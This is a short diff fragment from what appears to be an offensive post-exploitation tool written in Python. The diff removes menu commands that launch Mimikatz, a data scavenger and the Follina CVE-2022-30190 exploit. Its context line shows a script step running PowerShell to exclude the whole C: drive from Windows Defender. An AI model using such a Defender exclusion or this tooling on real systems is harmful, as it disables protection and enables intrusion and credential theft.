@@ -96,21 +96,6 @@ objShell.Run("powershell -Command Add-MpPreference -ExclusionPath 'C:\\'"), 0, T
         print_msg("[+] VBS script created at sessions/aav.vbs")
 
     @cmd2.with_category(post_exploitation_category)
-    def do_mimikatzpy(self, line):
-        """Run Mimikatz over Python (impacket style)."""
-        self.cmd("python3 modules/mimikatz.py")
-
-    @cmd2.with_category(post_exploitation_category)
-    def do_scavenger(self, line):
-        """Run the Scavenger post-exploitation data collector."""
-        self.cmd("python3 modules/scavenger.py")
-
-    @cmd2.with_category(post_exploitation_category)
-    def do_follina(self, line):
-        """Run the Follina (CVE-2022-30190) exploit setup."""
-        self.cmd("python3 modules/follina.py")
-
-    @cmd2.with_category(post_exploitation_category)
     def do_shellcode(self, line):
         """Generate and manage shellcode."""
         if not line:
